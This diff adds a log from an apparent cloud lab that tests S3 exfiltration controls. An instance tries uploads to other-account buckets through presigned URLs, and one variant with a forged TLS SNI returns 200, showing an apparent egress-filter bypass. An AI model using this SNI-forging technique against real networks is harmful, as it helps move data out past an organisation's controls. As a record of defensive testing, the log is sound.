@@ -1,0 +1,102 @@
+step=2-exact-names instance=s3exfil-lab-workload started=20261213T201455Z
+
+== Instance
+$ cat /etc/amazon-linux-release
+Amazon Linux release 2023.12.20261211 (Amazon Linux)
+[exit 0, 3 ms]
+$ ip -brief address
+lo               UNKNOWN        127.0.0.1/8 ::1/128 
+ens5             UP             10.40.0.4/26 metric 512 fe80::ff:fdff:fe08:2133/64 
+[exit 0, 7 ms]
+$ ip -4 route
+default via 10.40.0.1 dev ens5 proto dhcp src 10.40.0.4 metric 512 
+10.40.0.0/26 dev ens5 proto kernel scope link src 10.40.0.4 metric 512 
+10.40.0.1 dev ens5 proto dhcp scope link src 10.40.0.4 metric 512 
+10.40.0.2 dev ens5 proto dhcp scope link src 10.40.0.4 metric 512 
+[exit 0, 11 ms]
+
+== The presigned URLs (read from SSM, not printed)
+attempts: same-region same-region-forged-sni same-region-path-style same-region-http same-region-http-forged-host same-region-dualstack same-region-accelerate same-region-accelerate-forged-sni other-region other-region-forged-sni
+
+== DNS: the addresses each name resolves to now (S3 answers from one shared pool, a different set each time)
+s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com 198.51.100.103 192.0.2.47 198.18.0.13 198.18.0.14 198.18.0.15 198.18.0.16 192.0.2.137 198.18.0.17 
+s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com 198.18.0.18 203.0.113.85 198.18.0.19 198.18.0.20 198.18.0.21 198.18.0.22 198.18.0.23 198.18.0.24 
+s3.us-east-1.amazonaws.com                                       198.18.0.25 198.18.0.26 198.18.0.27 198.18.0.28 198.18.0.29 198.18.0.30 203.0.113.148 198.18.0.31 
+s3exfil-lab-their-same-EXAMPLE5.s3.dualstack.us-east-1.amazonaws.com 198.18.0.32 198.18.0.33 198.51.100.233 198.18.0.34 198.18.0.35 198.18.0.36 198.18.0.37 198.18.0.38 
+s3exfil-lab-their-same-EXAMPLE5.s3-accelerate.amazonaws.com 198.18.0.39 
+s3exfil-lab-their-other-EXAMPLE6.s3.us-west-2.amazonaws.com 198.18.0.40 198.18.0.41 198.18.0.42 192.0.2.82 192.0.2.225 198.18.0.43 198.18.0.44 198.18.0.45 
+
+== Your bucket, with the instance's own role (AWS CLI)
+$ aws s3api put-object --cli-connect-timeout 5 --cli-read-timeout 10 --bucket s3exfil-lab-yours-EXAMPLE4 --key uploads/2-exact-names/20261213T201455Z.txt --body /var/lib/lab-checks/payload.txt --query ETag --output text
+"5b327988b39dba7ccc0ad141e0625ea2"
+[exit 0, 601 ms]
+
+== Their buckets, with presigned URLs from their account (curl)
+same-region                        sni=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+                                   host=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+                                   curl_exit=28 result=curl: (28) Connection timed out after 5006 milliseconds 000  5.007175
+
+same-region-forged-sni             sni=s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com
+                                   host=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+                                   curl_exit=0 result=200 198.18.0.46 0.128308
+
+same-region-path-style             sni=s3.us-east-1.amazonaws.com
+                                   host=s3.us-east-1.amazonaws.com
+                                   curl_exit=28 result=curl: (28) Connection timed out after 5001 milliseconds 000  5.002027
+
+same-region-dualstack              sni=s3exfil-lab-their-same-EXAMPLE5.s3.dualstack.us-east-1.amazonaws.com
+                                   host=s3exfil-lab-their-same-EXAMPLE5.s3.dualstack.us-east-1.amazonaws.com
+                                   curl_exit=28 result=curl: (28) Connection timed out after 5002 milliseconds 000  5.002722
+
+same-region-accelerate             sni=s3exfil-lab-their-same-EXAMPLE5.s3-accelerate.amazonaws.com
+                                   host=s3exfil-lab-their-same-EXAMPLE5.s3-accelerate.amazonaws.com
+                                   curl_exit=28 result=curl: (28) Connection timed out after 5002 milliseconds 000  5.002700
+
+same-region-accelerate-forged-sni  sni=s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com
+                                   host=s3exfil-lab-their-same-EXAMPLE5.s3-accelerate.amazonaws.com
+                                   curl_exit=0 result=403 198.18.0.47 0.026530 s3_error=AccessDenied (xAmznAuth cannot be null on this request)
+
+same-region-http                   connect=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+                                   host=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+                                   curl_exit=28 result=curl: (28) Operation timed out after 15002 milliseconds with 0 bytes received 000 198.18.0.48 15.002552
+
+same-region-http-forged-host       connect=s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com
+                                   host=s3exfil-lab-their-same-EXAMPLE5.s3.us-east-1.amazonaws.com
+                                   curl_exit=28 result=curl: (28) Operation timed out after 15002 milliseconds with 0 bytes received 000 198.18.0.49 15.002346
+
+other-region                       sni=s3exfil-lab-their-other-EXAMPLE6.s3.us-west-2.amazonaws.com
+                                   host=s3exfil-lab-their-other-EXAMPLE6.s3.us-west-2.amazonaws.com
+                                   curl_exit=28 result=curl: (28) Connection timed out after 5002 milliseconds 000  5.002854
+
+other-region-forged-sni            sni=s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com
+                                   host=s3exfil-lab-their-other-EXAMPLE6.s3.us-west-2.amazonaws.com
+                                   curl_exit=0 result=301 203.0.113.127 0.023243 s3_error=PermanentRedirect (The bucket you are attempting to access must be addressed using the specified endpoint. Please send all future requests to this endpoint.)
+
+
+== Control: allowed SNI (Systems Manager) to an address resolved for your bucket (no upload)
+control-sni-ip-mismatch            sni=ssm.us-east-1.amazonaws.com
+                                   connect=s3exfil-lab-yours-EXAMPLE4.s3.us-east-1.amazonaws.com
+                                   curl_exit=60 result=curl: (60) SSL: no alternative certificate subject name matches target hostname 'ssm.us-east-1.amazonaws.com' More details here: https://curl.se/docs/sslcerts.html  curl failed to verify the legitimacy of the server and therefore could not establish a secure connection to it. To learn more about this situation and how to fix it, please visit the webpage mentioned above. 000  0.016552 
+
+== Package repositories (S3 buckets owned by AWS)
+https://al2023-repos-$awsregion-de612dc2.s3$dualstack.$awsregion.$awsdomain/core/mirrors/$releasever/$basearch/$mirrorlist
+https://al2023-repos-$awsregion-de612dc2.s3$dualstack.$awsregion.$awsdomain/core/mirrors/$releasever/SRPMS/$mirrorlist
+$ timeout 60 dnf -q makecache --refresh --setopt=timeout=10 --setopt=retries=1
+[exit 124, 60008 ms]
+
+== Time sources
+$ chronyc -n sources
+MS Name/IP address         Stratum Poll Reach LastRx Last sample               
+===============================================================================
+^* 169.254.169.123               3   4   377     6  +3675ns[+5308ns] +/-  382us
+^? 203.0.113.125                0   7     0     -     +0ns[   +0ns] +/-    0ns
+^? 203.0.113.4                  0   8     0     -     +0ns[   +0ns] +/-    0ns
+^? 203.0.113.7                  0   8     0     -     +0ns[   +0ns] +/-    0ns
+^? 203.0.113.248                    0   7     0     -     +0ns[   +0ns] +/-    0ns
+^? 203.0.113.249                0   8     0     -     +0ns[   +0ns] +/-    0ns
+^? 198.18.0.50                0   8     0     -     +0ns[   +0ns] +/-    0ns
+^? 203.0.113.5                   0   8     0     -     +0ns[   +0ns] +/-    0ns
+^? 203.0.113.247                0   7     0     -     +0ns[   +0ns] +/-    0ns
+[exit 0, 19 ms]
+
+finished=20261213T201653Z
